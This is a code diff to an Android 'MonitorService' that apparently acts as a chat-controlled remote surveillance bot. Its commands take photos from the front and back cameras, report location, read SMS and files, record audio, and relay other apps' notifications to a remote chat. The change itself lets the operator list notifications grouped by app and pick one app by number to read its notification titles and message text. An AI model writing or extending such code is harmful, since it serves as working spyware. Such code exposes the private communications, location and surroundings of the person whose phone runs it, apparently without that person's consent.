@@ -91,6 +91,7 @@ class MonitorService : LifecycleService() {
 
     private val fileCache = mutableMapOf<String, List<FileEntry>>()
     private val folderFileCache = mutableMapOf<String, List<File>>()
+    private val notifSelection = mutableMapOf<String, List<String>>()
 
     private val httpClient = OkHttpClient.Builder()
         .connectTimeout(15, TimeUnit.SECONDS)
@@ -323,8 +324,10 @@ class MonitorService : LifecycleService() {
             text == "/camera"                      -> handleCamera(chatId, CameraSelector.DEFAULT_BACK_CAMERA)
             text == "/frontcam"                    -> handleCamera(chatId, CameraSelector.DEFAULT_FRONT_CAMERA)
             text == "/location"                    -> handleLocation(chatId)
-            text == "/notifications" || text == "/notif" -> handleNotifications(chatId)
-            text == "/notifclear"                  -> { NotificationStore.clear(this); sendMessage(chatId, "🗑 Notification history cleared.") }
+            text == "/notifications" || text == "/notif" -> handleNotificationApps(chatId)
+            text.startsWith("/notifications ")     -> handleNotificationSelection(chatId, text.removePrefix("/notifications ").trim().toIntOrNull() ?: 0, explicit = true)
+            text.startsWith("/notif ")             -> handleNotificationSelection(chatId, text.removePrefix("/notif ").trim().toIntOrNull() ?: 0, explicit = true)
+            text == "/notifclear"                  -> { NotificationStore.clear(this); notifSelection.remove(chatId); sendMessage(chatId, "🗑 Notification history cleared.") }
             text == "/files"                       -> handleFiles(chatId, "")
             text.startsWith("/files ")             -> handleFiles(chatId, text.removePrefix("/files "))
             text == "/sms"                         -> handleSms(chatId, "")
@@ -334,6 +337,7 @@ class MonitorService : LifecycleService() {
             text.matches(Regex("/audio\\d+"))      -> handleAudio(chatId, text.removePrefix("/audio").toIntOrNull() ?: 10)
             text.startsWith("/audio ")             -> handleAudio(chatId, text.removePrefix("/audio ").trim().toIntOrNull() ?: 10)
             text == "/audio"                       -> sendMessage(chatId, "ℹ️ Usage: /audio20 or /audio 30 (seconds to record, max 120)")
+            text.matches(Regex("\\d+"))            -> handleNotificationSelection(chatId, text.toIntOrNull() ?: 0, explicit = false)
             else -> { }
         }
     }
@@ -345,16 +349,20 @@ class MonitorService : LifecycleService() {
         sendMessage(chatId, reply)
     }
 
-    private fun handleNotifications(chatId: String) {
-        val hasAccess = try {
+    private fun ensureNotificationAccess(chatId: String): Boolean {
+        val ok = try {
             NotificationManagerCompat.getEnabledListenerPackages(this).contains(packageName)
         } catch (_: Exception) {
             false
         }
-        if (!hasAccess) {
+        if (!ok) {
             sendMessage(chatId, "⚠️ Notification access not granted. Enable it in Settings > Notification access.")
-            return
         }
+        return ok
+    }
+
+    private fun handleNotificationApps(chatId: String) {
+        if (!ensureNotificationAccess(chatId)) return
 
         val entries = NotificationStore.recent(this)
         if (entries.isEmpty()) {
@@ -362,8 +370,44 @@ class MonitorService : LifecycleService() {
             return
         }
 
+        val grouped = LinkedHashMap<String, MutableList<NotificationStore.Entry>>()
+        for (e in entries) grouped.getOrPut(e.pkg) { mutableListOf() }.add(e)
+        val orderedPkgs = grouped.keys.toList()
+        notifSelection[chatId] = orderedPkgs
+
+        val sb = StringBuilder("🔔 *Notifications (last 48h)*\n\n")
+        orderedPkgs.forEachIndexed { idx, pkg ->
+            val list = grouped[pkg] ?: return@forEachIndexed
+            val name = list.firstOrNull()?.app?.ifBlank { pkg } ?: pkg
+            val suffix = if (list.size == 1) "notification" else "notifications"
+            sb.append("${idx + 1}. *${mdEscape(name)}* — ${list.size} $suffix\n")
+        }
+        sb.append("\nReply with a number to view that app's notifications.")
+        sendMessage(chatId, sb.toString(), parseMode = "Markdown")
+    }
+
+    private fun handleNotificationSelection(chatId: String, number: Int, explicit: Boolean) {
+        val pkgs = notifSelection[chatId]
+        if (pkgs.isNullOrEmpty()) {
+            if (explicit) sendMessage(chatId, "⚠️ Send /notifications first.")
+            return
+        }
+        if (!ensureNotificationAccess(chatId)) return
+        if (number < 1 || number > pkgs.size) {
+            if (explicit) sendMessage(chatId, "❌ Number out of range. Choose 1–${pkgs.size}.")
+            return
+        }
+
+        val pkg = pkgs[number - 1]
+        val entries = NotificationStore.recent(this).filter { it.pkg == pkg }
+        if (entries.isEmpty()) {
+            sendMessage(chatId, "📭 No recent notifications for that app.")
+            return
+        }
+
+        val appName = entries.first().app.ifBlank { pkg }
         val fmt = SimpleDateFormat("MM-dd HH:mm", Locale.getDefault())
-        val sb  = StringBuilder("🔔 *Notifications (last 48h)* (${entries.size}):\n\n")
+        val sb  = StringBuilder("🔔 *${mdEscape(appName)}* (${entries.size}):\n\n")
 
         fun flush() {
             sendMessage(chatId, sb.toString().trimEnd(), parseMode = "Markdown")
@@ -373,9 +417,8 @@ class MonitorService : LifecycleService() {
         for (n in entries) {
             val title = n.title.ifBlank { "(no title)" }
             val line = buildString {
-                append("• *").append(mdEscape(n.app)).append("*\n")
+                append("• *").append(mdEscape(title)).append("*\n")
                 append("   🕐 ").append(fmt.format(Date(n.timeMs))).append("\n")
-                append("   ").append(mdEscape(title)).append("\n")
                 if (n.text.isNotBlank()) append("   ").append(mdEscape(n.text)).append("\n")
                 append("\n")
             }
